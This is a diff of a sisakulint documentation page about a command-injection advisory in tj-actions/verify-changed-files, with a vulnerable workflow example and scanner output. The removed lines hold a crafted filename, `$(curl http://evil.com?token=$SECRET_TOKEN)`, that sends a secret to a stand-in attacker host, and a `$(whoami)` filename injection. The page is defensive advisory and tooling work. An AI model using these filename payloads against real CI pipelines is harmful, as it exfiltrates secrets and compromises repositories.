@@ -1,57 +1,37 @@
 ---
-title: "GHSA-ghm2-rq8q-wrhc"
+title: "Verify Changed Files: unsafe output consumption"
 weight: 21
 ---
 
-# GHSA-ghm2-rq8q-wrhc: Command Injection via Malicious Filenames in tj-actions/verify-changed-files
+# GHSA-ghm2-rq8q-wrhc: Verify Changed Files: unsafe output consumption
 
-## Summary
+## Advisory
 
-| Field | Value |
-|-------|-------|
-| **Advisory ID** | GHSA-ghm2-rq8q-wrhc |
-| **Package** | tj-actions/verify-changed-files |
-| **Severity** | High (CVSS 7.7) |
-| **Vulnerability Type** | Command Injection (CWE-20, CWE-77) |
-| **Affected Versions** | < 17 |
-| **Fixed Version** | 17 |
-| **Published** | 2024-01-12 |
-| **Advisory URL** | https://github.com/advisories/GHSA-ghm2-rq8q-wrhc |
+verify-changed-files returned attacker-controlled filenames that could become shell code if a consuming workflow inserted the output directly into run. The vulnerability depends on the consumer, not merely on the existence of an output.
 
-## Vulnerability Description
+The [GitHub Advisory Database record](https://github.com/advisories/GHSA-ghm2-rq8q-wrhc) is the source for the affected versions and publication date below. Advisory severity is separate from sisakulint finding severity.
 
-The `tj-actions/verify-changed-files` action (versions < 17) is vulnerable to command injection through malicious filenames. The action returns a list of changed files, but filenames containing special characters like `;` and backticks can be exploited when the output is used directly in a `run` block without proper sanitization.
+| Field | Advisory record |
+|---|---|
+| CVE | CVE-2023-52137 |
+| Advisory severity | high |
+| Database publication | 2024-01-02 |
 
-**Technical Details:**
-- CVSS Score: 7.7/10 (CVSS:3.1/AV:N/AC:H/PR:L/UI:N/S:C/C:H/I:L/A:L)
-- CWE-20: Improper Input Validation
-- CWE-77: Improper Neutralization of Special Elements used in a Command (Command Injection)
-- EPSS: 0.621% (70th percentile)
-- Attack Complexity: High (requires specific workflow configuration)
-- Scope Change: Yes - can impact resources beyond the vulnerable component
+| Package | Affected versions | First patched version in this range |
+|---|---|---|
+| `tj-actions/verify-changed-files` | `< 17` | `17` |
 
-**Attack Scenario:**
-An attacker submits a pull request with a specially crafted filename (e.g., `$(whoami).txt`). When the workflow executes and the filename flows into a step that uses the output directly in bash commands, the injected commands execute on the GitHub Runner. This can lead to arbitrary code execution and potential secret exfiltration, including `GITHUB_TOKEN`, especially when triggered on events other than `pull_request` (e.g., `push`).
+## How the vulnerability works
 
-**Resolution:**
-The fix introduces a `safe_output` input enabled by default that escapes special characters for bash environments. The recommended secure practice is to use environment variables to store outputs rather than direct substitution.
+The producer reports filenames, while the consumer decides whether those filenames remain data. Direct substitution into `run` causes the output's bytes to become shell source before the command executes. A filename escaping scheme designed for another representation cannot be assumed to preserve this boundary.
 
-**The Fix (v17):**
-- Added `safe_output` input parameter (enabled by default)
-- Escapes shell metacharacters before output
-- Commits: 498d3f316f501aa72485060e8c96fde7b2014f12, 592e305da041c09a009afa4a43c97d889bed65c3
+Inspect every consumer, including loops and logging statements. Use a structured list or an explicitly defined filename transport, and pass each filename as an argument. A quoted environment variable containing the whole list prevents source injection but does not magically split the list into the original files; representation and execution safety both need attention.
 
-### Attack Scenario
+## Documentation example
 
-1. Attacker creates a file with malicious name: `file.txt$(curl http://evil.com?token=$SECRET_TOKEN)`
-2. Commits the file and opens a pull request
-3. The `pull_request_target` workflow triggers with elevated privileges
-4. The action's `changed_files` output includes the malicious filename
-5. When the workflow uses this output in a shell command, the injected command executes
-6. Secrets can be exfiltrated or repository can be compromised
+This simplified example is retained from the site’s earlier case study. It is not a complete checkout of the affected project or an exact copy of the advisory’s proof of concept. The result below applies only to this YAML.
 
-## Vulnerable Pattern
-
+<!-- sisakulint-case-example:start -->
 ```yaml
 on:
   pull_request_target:
@@ -84,115 +64,47 @@ jobs:
             echo "Processing: $file"
           done
 ```
+<!-- sisakulint-case-example:end -->
 
-### Why This is Vulnerable
+## Reproduced result with v0.4.2
 
-- Step outputs with filenames are substituted directly into shell commands
-- No quoting or sanitization of filename values
-- Shell interprets special characters in filenames as commands
-- `pull_request_target` provides elevated privileges for exploitation
+This is an offline scan of the single example above, saved as `.github/workflows/example.yml` in an otherwise empty directory. No repository facts, external action files, acceptance file or network access were supplied.
 
-## Safe Pattern
-
-```yaml
-on:
-  pull_request_target:
-    types: [opened, synchronize]
-
-jobs:
-  verify-files:
-    runs-on: ubuntu-latest
-    permissions:
-      contents: read
-      pull-requests: read
-    steps:
-      - uses: actions/checkout@v4
-        with:
-          ref: ${{ github.event.pull_request.head.sha }}
-
-      - name: Verify changed files
-        id: verify-changed-files
-        run: |
-          CHANGED_FILES="file1.txt file2.txt"
-          echo "changed_files=$CHANGED_FILES" >> "$GITHUB_OUTPUT"
-
-      - name: Process changed files
-        env:
-          CHANGED_FILES: ${{ steps.verify-changed-files.outputs.changed_files }}
-        run: |
-          # Safe: Use environment variable
-          echo "Changed files: $CHANGED_FILES"
-
-          # Safe: Proper iteration with quoting
-          while IFS= read -r file; do
-            echo "Processing: $file"
-          done <<< "$CHANGED_FILES"
+```sh
+sisakulint --root example-root --format json
 ```
 
-### Why This is Safe
+| Reported kind | Certainty | Severity | Locations |
+|---|---|---|---|
+| [code-injection]({{< ref "docs/rules/code-injection.md" >}}) · `step-output-run` | inconclusive | critical | 28:27, 25:36 |
+| [commit-sha]({{< ref "docs/rules/commit-sha.md" >}}) · `unpinned` | confirmed | high | 12:32 |
 
-- Environment variables prevent shell expansion during assignment
-- Proper iteration using `while read` with here-string
-- Filenames treated as literal strings
-- No shell interpretation of special characters
+Exit code: **9**. Locations are `line:column` in the displayed example. `conditional` requires an unanswered fact; `inconclusive` means the scanner did not establish whether the reported location has the vulnerability. Neither means a confirmed exploit.
 
-## Detection in sisakulint
+### Quality results
 
-### Expected Rules
+| Reported kind | Certainty | Locations |
+|---|---|---|
+| [dependabot-github-actions]({{< ref "docs/rules/dependabot-github-actions.md" >}}) · `no-update-tool` | confirmed | 12:32 |
 
-- **CodeInjectionCriticalRule** - Should detect direct usage of step outputs containing filenames in shell commands
-- **OutputClobberingCriticalRule** - Should detect unsafe output clobbering patterns
-- **UntrustedCheckoutRule** - Should detect checkout of untrusted PR code
+These have no security severity and set no exit-code bit. The empty example directory contains no Dependabot or Renovate configuration, so update-tool findings describe that fixture, not the original project.
 
-### sisakulint Detection Result
+## Relationship to the advisory
 
-```
-script/actions/advisory/GHSA-ghm2-rq8q-wrhc-vulnerable.yaml:23:16: checking out untrusted code from pull request in workflow with privileged trigger 'pull_request_target' (line 10). This allows potentially malicious code from external contributors to execute with access to repository secrets. Use 'pull_request' trigger instead, or avoid checking out PR code when using 'pull_request_target'. See https://gh-intel.github.io/lint/docs/rules/untrustedcheckout/ for more details [untrusted-checkout]
-```
+[code-injection]({{< ref "docs/rules/code-injection.md" >}}) reports direct source interpolation it can analyze. An unknown third-party action output can instead be inconclusive (the `step-output-remote-action` form). The scanner must not be described as proving every producer-to-consumer taint path.
 
-### Analysis
+The [known-vulnerable-actions]({{< ref "docs/rules/known-vulnerable-actions.md" >}}) rule is fact-dependent and is skipped by this default offline run. Use action/advisory facts or an online scan to evaluate version matches. A database match and a demonstrated exploit are different conclusions.
 
-| Detected | Rule | Category Match |
-|----------|------|----------------|
-| Yes | untrusted-checkout | Yes |
-| Partial | code-injection-critical | No (not for step outputs) |
+## Remediation
 
-sisakulint **partially detects** this vulnerability:
-1. **UntrustedCheckoutRule** - Successfully detects checkout of untrusted PR code with `pull_request_target` trigger
-2. **CodeInjectionCriticalRule** - Does not currently detect step output usage in shell commands (this is a limitation for detecting the specific command injection via malicious filenames pattern)
+Update the action and avoid treating its output as shell source. Use a data interface that preserves filenames correctly; shell word splitting is not a reliable filename parser.
 
-## Mitigation Strategies
+A rule appearing in a result does not imply an automatic fix is available. Consult the current rule page for its fix kinds and review requirements.
 
-1. **Use Environment Variables** (Recommended)
-   - Always pass step outputs through environment variables
-   - Prevents shell expansion of special characters
+## Sources and reproducibility
 
-2. **Proper Iteration Techniques**
-   - Use `while IFS= read -r` instead of `for` loops
-   - Properly quote variables
-   - Use here-strings or here-docs for input
-
-3. **Update to Fixed Version**
-   - Upgrade to `tj-actions/verify-changed-files@v17.0.0` or later
-   - Fixed version properly escapes filenames
-
-4. **Filename Validation**
-   - Validate filenames match expected patterns
-   - Reject files with suspicious characters
-   - Use null-terminated output when possible
-
-## References
-
-- GitHub Advisory: https://github.com/advisories/GHSA-ghm2-rq8q-wrhc
-- Repository Security Advisory: https://github.com/tj-actions/verify-changed-files/security/advisories/GHSA-ghm2-rq8q-wrhc
-- Security Patch Commits:
-  - https://github.com/tj-actions/verify-changed-files/commit/498d3f316f501aa72485060e8c96fde7b2014f12
-  - https://github.com/tj-actions/verify-changed-files/commit/592e305da041c09a009afa4a43c97d889bed65c3
-- tj-actions/verify-changed-files Repository: https://github.com/tj-actions/verify-changed-files
-- CVE: CVE-2023-52137
-- CWE-20: Improper Input Validation
-- CWE-77: Improper Neutralization of Special Elements used in a Command
-- OWASP: Command Injection
-- Related sisakulint rules:
-  - [Code Injection Rule]({{< ref "../rules/codeinjectioncritical.md" >}})
-  - [Output Clobbering Rule]({{< ref "../rules/outputclobbering.md" >}})
+- [Primary advisory](https://github.com/advisories/GHSA-ghm2-rq8q-wrhc)
+- [v0.4.2 README](https://github.com/gh-intel/sisakulint/blob/v0.4.2/README.md) and [migration guide](https://github.com/gh-intel/sisakulint/blob/v0.4.2/MIGRATION.md)
+- [Released code-injection implementation](https://github.com/gh-intel/sisakulint/blob/v0.4.2/actions/rules/codeinjection.go)
+- [Released known-vulnerable-actions implementation](https://github.com/gh-intel/sisakulint/blob/v0.4.2/actions/rules/knownvulnerableactions.go)
+- [Case-example methodology]({{< ref "docs/advisory/_index.md" >}}#reproducing-the-examples)
